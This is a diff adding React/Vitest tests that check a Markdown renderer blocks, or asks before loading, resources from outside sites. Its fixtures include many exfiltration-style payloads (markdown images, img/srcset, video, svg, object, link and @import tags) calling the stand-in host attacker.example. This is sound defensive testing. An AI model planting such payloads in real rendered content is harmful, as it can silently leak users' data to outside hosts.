@@ -1,5 +1,6 @@
 import { render, screen } from "@testing-library/react";
-import { describe, it, expect } from "vitest";
+import userEvent from "@testing-library/user-event";
+import { describe, it, expect, vi } from "vitest";
 import { sanitize } from "hast-util-sanitize";
 import type { Element, Root } from "hast";
 
@@ -392,5 +393,107 @@ describe("MARKDOWN_SANITIZE_SCHEMA", () => {
     const relProp = a?.properties?.rel;
     const rel = Array.isArray(relProp) ? relProp.join(" ") : relProp;
     expect(rel).toBe("nofollow ugc");
+  });
+});
+
+describe("MarkdownRenderer images", () => {
+  // Every attribute and element that makes a browser fetch something by itself.
+  const loadingUrls = (container: HTMLElement) =>
+    Array.from(
+      container.querySelectorAll(
+        "[src], [srcset], [poster], [background], [data], link, image, use, object, embed",
+      ),
+    ).map((element) => element.outerHTML);
+
+  it.each([
+    ["markdown", "![secret](https://attacker.example/?d=1)"],
+    ["an <img> tag", '<img src="https://attacker.example/?d=1" alt="secret">'],
+    ["a protocol-relative URL", "![secret](//attacker.example/?d=1)"],
+    ["a backslash URL", '<img src="/\\attacker.example/?d=1" alt="secret">'],
+    [
+      "srcset",
+      '<img src="https://attacker.example/a" srcset="https://attacker.example/b 2x" alt="secret">',
+    ],
+  ])(
+    "asks before loading another site's image from %s",
+    async (_name, markdown) => {
+      // Arrange
+      const user = userEvent.setup();
+      const { container } = render(
+        <MarkdownRenderer>{markdown}</MarkdownRenderer>,
+      );
+      expect(loadingUrls(container)).toEqual([]);
+      const show = screen.getByRole("button", { name: /secret/ });
+
+      // Act
+      await user.click(show);
+
+      // Assert
+      const img = container.querySelector("img")!;
+      expect(new URL(img.src).host).toBe("attacker.example");
+      expect(img).toHaveAttribute("referrerpolicy", "no-referrer");
+      expect(img).toHaveAttribute("loading", "lazy");
+      expect(img).not.toHaveAttribute("srcset");
+    },
+  );
+
+  it.each([
+    '<picture><source srcset="https://attacker.example/?d=1"><img src="/logo.png"></picture>',
+    '<video src="https://attacker.example/?d=1" poster="https://attacker.example/p" autoplay></video>',
+    '<audio src="https://attacker.example/?d=1" autoplay></audio>',
+    '<svg><image href="https://attacker.example/?d=1"/></svg>',
+    '<object data="https://attacker.example/?d=1"></object><embed src="https://attacker.example/?d=1">',
+    '<table background="https://attacker.example/?d=1"><tr><td background="https://attacker.example/?d=1">x</td></tr></table>',
+    '<input type="image" src="https://attacker.example/?d=1">',
+    '<link rel="stylesheet" href="https://attacker.example/?d=1">',
+    '<style>@import "https://attacker.example/?d=1";</style>',
+  ])("lets no other tag load from another site: %s", (markdown) => {
+    const { container } = render(
+      <MarkdownRenderer>{markdown}</MarkdownRenderer>,
+    );
+
+    expect(loadingUrls(container).join("")).not.toContain("attacker.example");
+  });
+
+  it.each(["/logo.png", `${window.location.origin}/api/file.png`])(
+    "loads the app's own image %s at once",
+    (src) => {
+      render(<MarkdownRenderer>{`![Logo](${src})`}</MarkdownRenderer>);
+
+      expect(screen.getByRole("img", { name: "Logo" })).toHaveAttribute(
+        "src",
+        src,
+      );
+    },
+  );
+
+  it("asks again when the address changes after the click", async () => {
+    const user = userEvent.setup();
+    const { container, rerender } = render(
+      <MarkdownRenderer content="![a](https://one.example/a)" />,
+    );
+    await user.click(screen.getByRole("button"));
+
+    rerender(<MarkdownRenderer content="![a](https://two.example/?d=1)" />);
+
+    expect(loadingUrls(container)).toEqual([]);
+  });
+
+  it("does not follow the link around a blocked image", async () => {
+    const user = userEvent.setup();
+    const onClick = vi.fn((event: React.MouseEvent) => event.defaultPrevented);
+    render(
+      <div onClick={onClick}>
+        <MarkdownRenderer
+          includeStandard
+          content="[![badge](https://img.example/b.svg)](https://ci.example)"
+        />
+      </div>,
+    );
+
+    await user.click(screen.getByRole("button", { name: /badge/ }));
+
+    expect(screen.getByRole("img", { name: "badge" })).toBeInTheDocument();
+    expect(onClick).not.toHaveBeenCalled();
   });
 });
